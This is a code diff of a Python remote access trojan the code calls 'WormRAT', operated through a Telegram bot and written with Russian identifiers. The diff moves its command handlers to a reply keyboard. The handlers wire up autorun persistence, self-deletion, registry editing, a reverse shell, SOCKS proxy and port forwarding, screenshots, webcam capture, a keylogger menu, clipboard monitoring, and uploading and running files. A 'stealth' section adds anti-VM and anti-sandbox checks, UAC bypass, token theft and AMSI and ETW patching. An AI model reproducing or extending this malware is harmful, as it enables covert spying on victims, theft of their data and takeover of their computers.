-        tg_отправить(автозапуск(), кб_система())
+    if т == "📌 Автозапуск x3":
+        tg_отправить(автозапуск(), rkb_система())
         return
-    if данные == "unpersist":
-        tg_отправить(убрать_автозапуск(), кб_система())
+    if т == "📌 Убрать автозапуск":
+        tg_отправить(убрать_автозапуск(), rkb_система())
         return
-    if данные == "startup_list":
-        tg_отправить(f"<pre>{html.escape(список_автозагрузки())}</pre>", кб_система())
+    if т == "📋 Список автозагрузки":
+        tg_отправить(f"<pre>{html.escape(список_автозагрузки())}</pre>", rkb_система())
         return
-    if данные == "uninstall":
+    if т == "🗑 Самоудаление":
         самоудаление()
         return
-
-    if данные == "processes":
-        tg_отправить(f"<pre>{html.escape(процессы())}</pre>", кб_система())
+    if т == "🧩 Процессы":
+        tg_отправить(f"<pre>{html.escape(процессы())}</pre>", rkb_система())
         return
-    if данные == "services":
-        tg_отправить(f"<pre>{html.escape(службы())}</pre>", кб_система())
+    if т == "🧩 Службы":
+        tg_отправить(f"<pre>{html.escape(службы())}</pre>", rkb_система())
         return
-    if данные == "registry":
+    if т == "📝 Реестр чтение":
         СОСТОЯНИЕ["ожидание"] = "registry_read"
-        tg_отправить("📝 Введи путь (HKLM\\... или HKCU\\...):", кб_назад())
+        tg_отправить("📝 Введи путь (HKLM\\... или HKCU\\...):", rkb_система())
         return
-    if данные == "registry_write":
+    if т == "📝 Реестр запись":
         СОСТОЯНИЕ["ожидание"] = "registry_write"
-        tg_отправить("📝 Введи: путь|имя|значение (через |):", кб_назад())
+        tg_отправить("📝 Введи: путь|имя|значение (через |):", rkb_система())
         return
-    if данные == "registry_delete":
+    if т == "📝 Реестр удалить":
         СОСТОЯНИЕ["ожидание"] = "registry_delete"
-        tg_отправить("📝 Введи: путь|имя (через |):", кб_назад())
+        tg_отправить("📝 Введи: путь|имя (через |):", rkb_система())
         return
-    if данные == "battery":
-        tg_отправить(батарея(), кб_система())
+    if т == "🔋 Батарея":
+        tg_отправить(батарея(), rkb_система())
         return
-    if данные == "drivers":
-        tg_отправить(f"<pre>{html.escape(драйверы())}</pre>", кб_система())
+    if т == "⚙ Драйверы":
+        tg_отправить(f"<pre>{html.escape(драйверы())}</pre>", rkb_система())
         return
-    if данные == "uptime":
-        tg_отправить(аптайм(), кб_система())
+    if т == "⏱ Аптайм":
+        tg_отправить(аптайм(), rkb_система())
         return
-    if данные == "rdp_on":
-        tg_отправить(rdp_вкл(), кб_система())
+    if т == "🖥 RDP вкл":
+        tg_отправить(rdp_вкл(), rkb_система())
         return
-    if данные == "rdp_off":
-        tg_отправить(rdp_выкл(), кб_система())
+    if т == "🖥 RDP выкл":
+        tg_отправить(rdp_выкл(), rkb_система())
         return
-    if данные == "process_kill":
+    if т == "❌ Убить процесс":
         СОСТОЯНИЕ["ожидание"] = "process_kill"
-        tg_отправить("❌ Введи имя процесса (например notepad.exe):", кб_назад())
+        tg_отправить("❌ Введи имя процесса (например notepad.exe):", rkb_система())
         return
-    if данные == "process_start":
+    if т == "▶️ Запустить процесс":
         СОСТОЯНИЕ["ожидание"] = "process_start"
-        tg_отправить("▶️ Введи путь к exe:", кб_назад())
+        tg_отправить("▶️ Введи путь к exe:", rkb_система())
         return
-    if данные == "service_start":
+    if т == "▶️ Старт службы":
         СОСТОЯНИЕ["ожидание"] = "service_start"
-        tg_отправить("▶️ Введи имя службы:", кб_назад())
+        tg_отправить("▶️ Введи имя службы:", rkb_система())
         return
-    if данные == "service_stop":
+    if т == "⏹ Стоп службы":
         СОСТОЯНИЕ["ожидание"] = "service_stop"
-        tg_отправить("⏹ Введи имя службы:", кб_назад())
+        tg_отправить("⏹ Введи имя службы:", rkb_система())
         return
 
-    if данные == "netstat":
-        tg_отправить(f"<pre>{html.escape(netstat())}</pre>", кб_сеть())
+    # --- сеть ---
+    if т == "Соединения":
+        tg_отправить(f"<pre>{html.escape(netstat())}</pre>", rkb_сеть())
         return
-    if данные == "wifi":
-        tg_отправить(f"<pre>{html.escape(wifi_профили())}</pre>", кб_сеть())
+    if т == "Wi-Fi все":
+        tg_отправить(f"<pre>{html.escape(wifi_профили())}</pre>", rkb_сеть())
         return
-    if данные == "wifi_current":
-        tg_отправить(f"<pre>{html.escape(wifi_текущий())}</pre>", кб_сеть())
+    if т == "Wi-Fi текущий":
+        tg_отправить(f"<pre>{html.escape(wifi_текущий())}</pre>", rkb_сеть())
         return
-    if данные == "ipconfig":
-        tg_отправить(f"<pre>{html.escape(ipconfig())}</pre>", кб_сеть())
+    if т == "IP-конфиг":
+        tg_отправить(f"<pre>{html.escape(ipconfig())}</pre>", rkb_сеть())
         return
-    if данные == "browsers":
-        tg_отправить(f"<pre>{html.escape(браузеры())}</pre>", кб_сеть())
+    if т == "Браузеры":
+        tg_отправить(f"<pre>{html.escape(браузеры())}</pre>", rkb_сеть())
         return
-    if данные == "installed":
-        tg_отправить(
-            f"<pre>{html.escape(установленные_программы())}</pre>", кб_сеть())
+    if т == "Программы":
+        tg_отправить(f"<pre>{html.escape(установленные_программы())}</pre>", rkb_сеть())
         return
-    if данные == "users":
-        tg_отправить(f"<pre>{html.escape(пользователи())}</pre>", кб_сеть())
+    if т == "👥 Пользователи":
+        tg_отправить(f"<pre>{html.escape(пользователи())}</pre>", rkb_сеть())
         return
-    if данные == "ports":
-        tg_отправить(f"<pre>{html.escape(порты())}</pre>", кб_сеть())
+    if т == "🔌 Порты":
+        tg_отправить(f"<pre>{html.escape(порты())}</pre>", rkb_сеть())
         return
-
-    if данные == "ping":
+    if т == "📡 Ping":
         СОСТОЯНИЕ["ожидание"] = "ping"
-        tg_отправить("📡 Введи хост:", кб_назад())
+        tg_отправить("📡 Введи хост:", rkb_сеть())
         return
-    if данные == "dns":
+    if т == "🔍 DNS":
         СОСТОЯНИЕ["ожидание"] = "dns"
-        tg_отправить("🔍 Введи хост:", кб_назад())
+        tg_отправить("🔍 Введи хост:", rkb_сеть())
         return
-    if данные == "traceroute":
+    if т == "🧭 Traceroute":
         СОСТОЯНИЕ["ожидание"] = "traceroute"
-        tg_отправить("🧭 Введи хост:", кб_назад())
+        tg_отправить("🧭 Введи хост:", rkb_сеть())
         return
-    if данные == "reverse_shell":
+    if т == "🔗 Reverse shell":
         СОСТОЯНИЕ["ожидание"] = "reverse_shell"
-        tg_отправить("🔗 Введи хост:порт (например 1.2.3.4:4444):", кб_назад())
+        tg_отправить("🔗 Введи хост:порт (например 1.2.3.4:4444):", rkb_сеть())
         return
-    if данные == "socks":
+    if т == "🧦 SOCKS":
         СОСТОЯНИЕ["ожидание"] = "socks"
-        tg_отправить("🧦 Введи порт (например 1080):", кб_назад())
+        tg_отправить("🧦 Введи порт (например 1080):", rkb_сеть())
         return
-    if данные == "port_forward":
+    if т == "🔀 Port forward":
         СОСТОЯНИЕ["ожидание"] = "port_forward"
-        tg_отправить("🔀 Введи локальный_порт|хост:порт (например 8080|127.0.0.1:80):", кб_назад())
+        tg_отправить("🔀 Введи локальный_порт|хост:порт (например 8080|127.0.0.1:80):", rkb_сеть())
         return
-    if данные == "tor":
-        tg_отправить(tor_start(), кб_сеть())
+    if т == "🧅 Tor":
+        tg_отправить(tor_start(), rkb_сеть())
+        return
+    if т == "🧦 Стоп SOCKS":
+        tg_отправить(socks_stop(), rkb_сеть())
+        return
+    if т == "🔀 Стоп forward":
+        tg_отправить(port_forward_stop(), rkb_сеть())
         return
 
-    if данные == "msg":
+    # --- эффекты ---
+    if т == "💬 Окно-сообщение":
         СОСТОЯНИЕ["ожидание"] = "msg"
-        tg_отправить("💬 Введи текст сообщения:", кб_назад())
+        tg_отправить("💬 Введи текст сообщения:", rkb_эффекты())
         return
-    if данные == "beep":
-        tg_отправить(писк(), кб_эффекты())
+    if т == "🔊 Писк":
+        tg_отправить(писк(), rkb_эффекты())
         return
-    if данные == "wallpaper":
+    if т == "🖼 Обои":
         СОСТОЯНИЕ["ожидание"] = "wallpaper"
-        tg_отправить("🖼 Введи путь к картинке:", кб_назад())
+        tg_отправить("🖼 Введи путь к картинке:", rkb_эффекты())
         return
-    if данные == "open_url":
+    if т == "🌐 Открыть URL":
         СОСТОЯНИЕ["ожидание"] = "open_url"
-        tg_отправить("🌐 Введи URL:", кб_назад())
+        tg_отправить("🌐 Введи URL:", rkb_эффекты())
         return
-    if данные == "volume":
+    if т == "🔊 Громкость":
         СОСТОЯНИЕ["ожидание"] = "volume"
-        tg_отправить("🔊 Введи уровень 0-100 (или пусто — показать):", кб_назад())
+        tg_отправить("🔊 Введи уровень 0-100 (или пусто — показать):", rkb_эффекты())
         return
-    if данные == "brightness":
+    if т == "🔆 Яркость":
         СОСТОЯНИЕ["ожидание"] = "brightness"
-        tg_отправить("🔆 Введи уровень 0-100 (или пусто — показать):", кб_назад())
+        tg_отправить("🔆 Введи уровень 0-100 (или пусто — показать):", rkb_эффекты())
         return
-    if данные == "speak":
+    if т == "🗣 Голос":
         СОСТОЯНИЕ["ожидание"] = "speak"
-        tg_отправить("🗣 Введи текст для озвучки:", кб_назад())
+        tg_отправить("🗣 Введи текст для озвучки:", rkb_эффекты())
         return
-    if данные == "play_audio":
+    if т == "🎵 Музыка":
         СОСТОЯНИЕ["ожидание"] = "play_audio"
-        tg_отправить("🎵 Отправь аудиофайл (документом) — wav/mp3/ogg.", кб_назад())
+        tg_отправить("🎵 Отправь аудиофайл (документом) — wav/mp3/ogg.", rkb_эффекты())
         return
-    if данные == "stop_audio":
-        tg_отправить(остановить_аудио(), кб_эффекты())
+    if т == "⏹ Стоп аудио":
+        tg_отправить(остановить_аудио(), rkb_эффекты())
         return
 
-    if данные == "clipboard_get":
-        tg_отправить(
-            f"📋 Буфер:\n<pre>{html.escape(получить_буфер())}</pre>",
-            кб_буфер())
+    # --- буфер ---
+    if т == "📥 Буфер получить":
+        tg_отправить(f"📋 Буфер:\n<pre>{html.escape(получить_буфер())}</pre>", rkb_буфер())
         return
-    if данные == "clipboard_set":
+    if т == "📤 Буфер установить":
         СОСТОЯНИЕ["ожидание"] = "clipboard_set"
-        tg_отправить("📤 Введи текст для буфера:", кб_назад())
+        tg_отправить("📤 Введи текст для буфера:", rkb_буфер())
         return
-    if данные == "clipboard_clear":
-        tg_отправить(очистить_буфер(), кб_буфер())
+    if т == "🧹 Буфер очистить":
+        tg_отправить(очистить_буфер(), rkb_буфер())
         return
-    if данные == "clipboard_monitor":
-        tg_отправить(clipboard_monitor_start(), кб_буфер())
-        return
-
-    if данные == "anti_vm":
-        tg_отправить(anti_vm(), кб_стелс())
-        return
-    if данные == "anti_debug":
-        tg_отправить(anti_debug(), кб_стелс())
-        return
-    if данные == "anti_sandbox":
-        tg_отправить(anti_sandbox(), кб_стелс())
-        return
-    if данные == "masquerade":
-        tg_отправить(masquerade(), кб_стелс())
-        return
-    if данные == "uac_bypass":
-        tg_отправить(uac_bypass(), кб_стелс())
-        return
-    if данные == "priv_esc":
-        tg_отправить(priv_esc(), кб_стелс())
-        return
-    if данные == "token_steal":
-        tg_отправить(token_steal(), кб_стелс())
-        return
-    if данные == "amsi_bypass":
-        tg_отправить(amsi_bypass(), кб_стелс())
-        return
-    if данные == "etw_patch":
-        tg_отправить(etw_patch(), кб_стелс())
-        return
-    if данные == "watchdog":
-        tg_отправить(watchdog_start(), кб_стелс())
-        return
-    if данные == "watchdog_stop":
-        tg_отправить(watchdog_stop(), кб_стелс())
+    if т == "👁 Буфер монитор":
+        tg_отправить(clipboard_monitor_start(), rkb_буфер())
         return
 
-# ============================================================
-# ОБРАБОТКА ТЕКСТА
-# ============================================================
-def обработать_текст(текст):
-    т = текст.strip()
-    if т == "📸 Скриншот":
-        img = сделать_скриншот()
-        tg_отправить_фото(img, "📸 Скриншот", rkb_главная()) if img else tg_отправить("❌ Не удалось", rkb_главная())
+    # --- стелс ---
+    if т == "🔍 Anti-VM":
+        tg_отправить(anti_vm(), rkb_стелс())
         return
-    if т == "📷 Вебка":
-        img = сделать_фото_с_вебки()
-        tg_отправить_фото(img, "📷 Вебка", rkb_главная()) if img else tg_отправить("❌ Камера недоступна", rkb_главная())
+    if т == "🔍 Anti-Debug":
+        tg_отправить(anti_debug(), rkb_стелс())
         return
-    if т == "🎤 Звук":
-        tg_отправить("🎤 Выбери длительность:", кб_звук())
+    if т == "🔍 Anti-Sandbox":
+        tg_отправить(anti_sandbox(), rkb_стелс())
         return
-    if т == "💻 Инфо":
-        инфо = инфо_о_пк()
-        tg_отправить(f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>", rkb_главная())
+    if т == "🎭 Маскировка":
+        tg_отправить(masquerade(), rkb_стелс())
         return
-    if т == "📁 Файлы":
-        tg_отправить("📁 <b>Файлы</b>", кб_файлы())
+    if т == "⬆️ UAC bypass":
+        tg_отправить(uac_bypass(), rkb_стелс())
         return
-    if т == "⌨️ Команда":
-        СОСТОЯНИЕ["ожидание"] = "cmd"
-        tg_отправить("⌨️ Введи CMD-команду:", кб_назад())
+    if т == "👑 Privilege escalation":
+        tg_отправить(priv_esc(), rkb_стелс())
         return
-    if т == "🖥 CMD":
-        tg_отправить("🖥 <b>CMD</b>", кб_cmd())
+    if т == "🔑 Token steal":
+        tg_отправить(token_steal(), rkb_стелс())
         return
-    if т == "🖱 Управление":
-        tg_отправить("🖱 <b>Управление</b>", кб_управление())
+    if т == "🛡 AMSI bypass":
+        tg_отправить(amsi_bypass(), rkb_стелс())
         return
-    if т == "🔑 Кейлоггер":
-        tg_отправить("🔑 <b>Кейлоггер</b>", кб_кейлоггер())
+    if т == "🛡 ETW patch":
+        tg_отправить(etw_patch(), rkb_стелс())
         return
-    if т == "⚙️ Система":
-        tg_отправить("⚙️ <b>Система</b>", кб_система())
+    if т == "🐕 Watchdog":
+        tg_отправить(watchdog_start(), rkb_стелс())
         return
-    if т == "🌐 Сеть":
-        tg_отправить("🌐 <b>Сеть</b>", кб_сеть())
-        return
-    if т == "🎛 Эффекты":
-        tg_отправить("🎛 <b>Эффекты</b>", кб_эффекты())
-        return
-    if т == "📋 Буфер":
-        tg_отправить("📋 <b>Буфер</b>", кб_буфер())
-        return
-    if т == "🧹 Очистить":
-        tg_отправить("🧹 Очищено", {"remove_keyboard": True})
-        return
-    if т == "🔄 Меню":
-        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
+    if т == "⏹ Стоп watchdog":
+        tg_отправить(watchdog_stop(), rkb_стелс())
         return
 
+    # --- ожидание ввода ---
     ожидание = СОСТОЯНИЕ.get("ожидание")
     СОСТОЯНИЕ["ожидание"] = None
 
-    if ожидание == "shell":
-        tg_отправить(f"<pre>{html.escape(выполнить_команду(текст))}</pre>", rkb_главная())
-        return
     if ожидание == "cmd":
         tg_отправить(f"<pre>{html.escape(выполнить_cmd(текст))}</pre>", rkb_главная())
         return
     if ожидание == "ls":
-        tg_отправить(f"<pre>{html.escape(список_файлов(текст))}</pre>", кб_файлы())
+        tg_отправить(f"<pre>{html.escape(список_файлов(текст))}</pre>", rkb_файлы())
         return
     if ожидание == "cd":
-        tg_отправить(f"<pre>{html.escape(перейти_в_папку(текст))}</pre>", кб_файлы())
+        tg_отправить(f"<pre>{html.escape(перейти_в_папку(текст))}</pre>", rkb_файлы())
         return
     if ожидание == "rm":
-        tg_отправить(удалить_файл(текст), кб_файлы())
+        tg_отправить(удалить_файл(текст), rkb_файлы())
         return
     if ожидание == "mkdir":
-        tg_отправить(создать_папку(текст), кб_файлы())
+        tg_отправить(создать_папку(текст), rkb_файлы())
         return
     if ожидание == "search":
-        tg_отправить(f"<pre>{html.escape(поиск_файлов(текст))}</pre>", кб_файлы())
+        tg_отправить(f"<pre>{html.escape(поиск_файлов(текст))}</pre>", rkb_файлы())
         return
     if ожидание == "download":
         данные = скачать_файл(текст)
         if данные:
-            tg_отправить_документ(данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}", кб_файлы())
+            tg_отправить_документ(данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}", rkb_файлы())
         else:
-            tg_отправить(f"❌ Не смог скачать {html.escape(текст)}", кб_файлы())
+            tg_отправить(f"❌ Не смог скачать {html.escape(текст)}", rkb_файлы())
         return
     if ожидание == "upload_path":
         СОСТОЯНИЕ["путь_загрузки"] = текст
         СОСТОЯНИЕ["ожидание"] = "upload_file"
-        tg_отправить("⬆️ Теперь отправь файл (документ):", кб_назад())
+        tg_отправить("⬆️ Теперь отправь файл (документ):", rkb_файлы())
         return
     if ожидание == "upload_file":
         СОСТОЯНИЕ["ожидание"] = "upload_file"
-        tg_отправить("⬆️ Жду файл (документ), не текст.", кб_назад())
+        tg_отправить("⬆️ Жду файл (документ), не текст.", rkb_файлы())
         return
     if ожидание == "upload_run":
         СОСТОЯНИЕ["ожидание"] = "upload_run"
-        tg_отправить("📥 Жду файл (документ), не текст.", кб_назад())
+        tg_отправить("📥 Жду файл (документ), не текст.", rkb_файлы())
         return
     if ожидание == "play_audio":
         СОСТОЯНИЕ["ожидание"] = "play_audio"
-        tg_отправить("🎵 Жду аудиофайл (документ), не текст.", кб_назад())
+        tg_отправить("🎵 Жду аудиофайл (документ), не текст.", rkb_эффекты())
         return
     if ожидание == "kb_type":
-        tg_отправить(ввести_текст(текст), кб_управление())
+        tg_отправить(ввести_текст(текст), rkb_управление())
         return
     if ожидание == "mouse_move":
         try:
             x, y = текст.split(",")
-            tg_отправить(двигать_мышь(x.strip(), y.strip()), кб_управление())
+            tg_отправить(двигать_мышь(x.strip(), y.strip()), rkb_управление())
         except Exception:
-            tg_отправить("❌ Формат: x,y", кб_управление())
+            tg_отправить("❌ Формат: x,y", rkb_управление())
         return
     if ожидание == "msg":
-        tg_отправить(показать_окно(текст), кб_эффекты())
+        tg_отправить(показать_окно(текст), rkb_эффекты())
         return
     if ожидание == "wallpaper":
-        tg_отправить(сменить_обои(текст), кб_эффекты())
+        tg_отправить(сменить_обои(текст), rkb_эффекты())
         return
     if ожидание == "open_url":
-        tg_отправить(открыть_url(текст), кб_эффекты())
+        tg_отправить(открыть_url(текст), rkb_эффекты())
         return
     if ожидание == "volume":
-        tg_отправить(громкость(текст if текст.strip() else None), кб_эффекты())
+        tg_отправить(громкость(текст if текст.strip() else None), rkb_эффекты())
         return
     if ожидание == "brightness":
-        tg_отправить(яркость(текст if текст.strip() else None), кб_эффекты())
+        tg_отправить(яркость(текст if текст.strip() else None), rkb_эффекты())
         return
     if ожидание == "speak":
-        tg_отправить(сказать(текст), кб_эффекты())
+        tg_отправить(сказать(текст), rkb_эффекты())
         return
     if ожидание == "audio_custom":
         try:
@@ -2278,70 +2142,70 @@ def обработать_текст(текст):
             if 1 <= сек <= 120:
                 _записать_и_отправить(сек)
             else:
-                tg_отправить("❌ 1-120", кб_звук())
+                tg_отправить("❌ 1-120", rkb_звук())
         except Exception:
-            tg_отправить("❌ Число", кб_звук())
+            tg_отправить("❌ Число", rkb_звук())
         return
     if ожидание == "clipboard_set":
-        tg_отправить(установить_буфер(текст), кб_буфер())
+        tg_отправить(установить_буфер(текст), rkb_буфер())
         return
     if ожидание == "registry_read":
-        tg_отправить(f"<pre>{html.escape(реестр_чтение(текст))}</pre>", кб_система())
+        tg_отправить(f"<pre>{html.escape(реестр_чтение(текст))}</pre>", rkb_система())
         return
     if ожидание == "registry_write":
         части = текст.split("|")
         if len(части) < 3:
-            tg_отправить("❌ Формат: путь|имя|значение", кб_система())
+            tg_отправить("❌ Формат: путь|имя|значение", rkb_система())
             return
-        tg_отправить(реестр_запись(части[0].strip(), части[1].strip(), части[2].strip()), кб_система())
+        tg_отправить(реестр_запись(части[0].strip(), части[1].strip(), части[2].strip()), rkb_система())
         return
     if ожидание == "registry_delete":
         части = текст.split("|")
         if len(части) < 2:
-            tg_отправить("❌ Формат: путь|имя", кб_система())
+            tg_отправить("❌ Формат: путь|имя", rkb_система())
             return
-        tg_отправить(реестр_удаление(части[0].strip(), части[1].strip()), кб_система())
+        tg_отправить(реестр_удаление(части[0].strip(), части[1].strip()), rkb_система())
         return
     if ожидание == "process_kill":
-        tg_отправить(убить_процесс(текст), кб_система())
+        tg_отправить(убить_процесс(текст), rkb_система())
         return
     if ожидание == "process_start":
-        tg_отправить(запустить_процесс(текст), кб_система())
+        tg_отправить(запустить_процесс(текст), rkb_система())
         return
     if ожидание == "service_start":
-        tg_отправить(служба_старт(текст), кб_система())
+        tg_отправить(служба_старт(текст), rkb_система())
         return
     if ожидание == "service_stop":
-        tg_отправить(служба_стоп(текст), кб_система())
+        tg_отправить(служба_стоп(текст), rkb_система())
         return
     if ожидание == "ping":
-        tg_отправить(f"<pre>{html.escape(пинг(текст))}</pre>", кб_сеть())
+        tg_отправить(f"<pre>{html.escape(пинг(текст))}</pre>", rkb_сеть())
         return
     if ожидание == "dns":
-        tg_отправить(f"<pre>{html.escape(dns_lookup(текст))}</pre>", кб_сеть())
+        tg_отправить(f"<pre>{html.escape(dns_lookup(текст))}</pre>", rkb_сеть())
         return
     if ожидание == "traceroute":
-        tg_отправить(f"<pre>{html.escape(traceroute(текст))}</pre>", кб_сеть())
+        tg_отправить(f"<pre>{html.escape(traceroute(текст))}</pre>", rkb_сеть())
         return
     if ожидание == "reverse_shell":
         try:
             хост, порт = текст.rsplit(":", 1)
-            tg_отправить(reverse_shell(хост.strip(), int(порт.strip())), кб_сеть())
+            tg_отправить(reverse_shell(хост.strip(), int(порт.strip())), rkb_сеть())
         except Exception:
-            tg_отправить("❌ Формат: хост:порт", кб_сеть())
+            tg_отправить("❌ Формат: хост:порт", rkb_сеть())
         return
     if ожидание == "socks":
         try:
-            tg_отправить(socks_start(int(текст.strip())), кб_сеть())
+            tg_отправить(socks_start(int(текст.strip())), rkb_сеть())
         except Exception:
-            tg_отправить("❌ Введи порт числом", кб_сеть())
+            tg_отправить("❌ Введи порт числом", rkb_сеть())
         return
     if ожидание == "port_forward":
         части = текст.split("|")
         if len(части) < 2:
-            tg_отправить("❌ Формат: локальный_порт|хост:порт", кб_сеть())
+            tg_отправить("❌ Формат: локальный_порт|хост:порт", rkb_сеть())
             return
-        tg_отправить(port_forward_start(части[0].strip(), части[1].strip()), кб_сеть())
+        tg_отправить(port_forward_start(части[0].strip(), части[1].strip()), rkb_сеть())
         return
 
     tg_отправить("❔ Не понял. /start — меню", rkb_главная())
@@ -2357,14 +2221,14 @@ def обработать_документ(doc):
     file_id = doc.get("file_id")
     r = _tg_вызов("getFile", {"file_id": file_id})
     if not r.get("ok"):
-        tg_отправить("❌ Не удалось получить файл", кб_файлы())
+        tg_отправить("❌ Не удалось получить файл", rkb_главная())
         return
     file_path = r["result"]["file_path"]
     url = f"https://api.telegram.org/file/bot{ТОКЕН}/{file_path}"
     try:
         данные = urllib.request.urlopen(url, timeout=60, context=_SSL_CTX).read()
     except Exception as e:
-        tg_отправить(f"❌ Ошибка скачивания: {html.escape(str(e))}", кб_файлы())
+        tg_отправить(f"❌ Ошибка скачивания: {html.escape(str(e))}", rkb_главная())
         return
 
     имя = doc.get("file_name") or f"file_{int(time.time())}.bin"
@@ -2372,20 +2236,20 @@ def обработать_документ(doc):
     if ожидание == "play_audio":
         res = проиграть_аудио(данные, имя)
         СОСТОЯНИЕ["ожидание"] = None
-        tg_отправить(f"<pre>{html.escape(res)}</pre>", кб_эффекты())
+        tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_эффекты())
         return
 
     if ожидание == "upload_run":
         res = загрузить_и_запустить(данные, имя)
         СОСТОЯНИЕ["ожидание"] = None
-        tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_главная())
+        tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_файлы())
         return
 
     цель = СОСТОЯНИЕ.get("путь_загрузки") or "C:\\Users\\Public\\uploaded.bin"
     res = загрузить_файл(цель, данные)
     СОСТОЯНИЕ["путь_загрузки"] = None
     СОСТОЯНИЕ["ожидание"] = None
-    tg_отправить(f"⬆️ {html.escape(res)} → {html.escape(цель)}", кб_файлы())
+    tg_отправить(f"⬆️ {html.escape(res)} → {html.escape(цель)}", rkb_файлы())
 
 # ============================================================
 # ОПРОС TELEGRAM
@@ -2424,9 +2288,9 @@ def цикл_опроса():
                 _сохранить_offset(offset)
                 if "callback_query" in upd:
                     try:
-                        обработать_кнопку(upd["callback_query"])
-                    except Exception as e:
-                        print("[!] кнопка:", e)
+                        tg_ответ_на_кнопку(upd["callback_query"].get("id"))
+                    except Exception:
+                        pass
                 elif "message" in upd:
                     msg = upd["message"]
                     if "document" in msg:
